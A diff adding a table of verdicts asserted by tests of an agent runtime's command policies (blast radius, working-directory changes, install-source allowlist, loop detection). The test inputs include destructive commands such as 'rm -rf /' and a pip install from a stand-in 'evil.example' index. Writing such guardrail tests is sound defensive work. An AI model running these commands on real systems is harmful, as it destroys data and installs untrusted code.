@@ -1,0 +1,14 @@
+# Verdicts asserted by agent-runtime/omnigent-demo/tests/test_policies.py against config.yaml
+$ pytest -v tests/
+| policy | command | verdict |
+|---|---|---|
+| blast_radius | rm -rf / | DENY |
+| blast_radius | git reset --hard origin/main | DENY |
+| blast_radius | rm -rf ./build | ASK |
+| blast_radius | git commit -m 'wip' | ALLOW |
+| block_working_dir_changes | cd /etc && ls | DENY |
+| block_working_dir_changes | ls /etc | ALLOW |
+| ask_on_os_tools | ls /etc | ASK |
+| install_source_allowlist | pip install --index-url http://evil.example/simple foo | ASK |
+| detect_loop | pytest -q, three times | ALLOW, ALLOW, ASK |
+| max_tool_calls_per_session | ls, at the session limit | DENY |
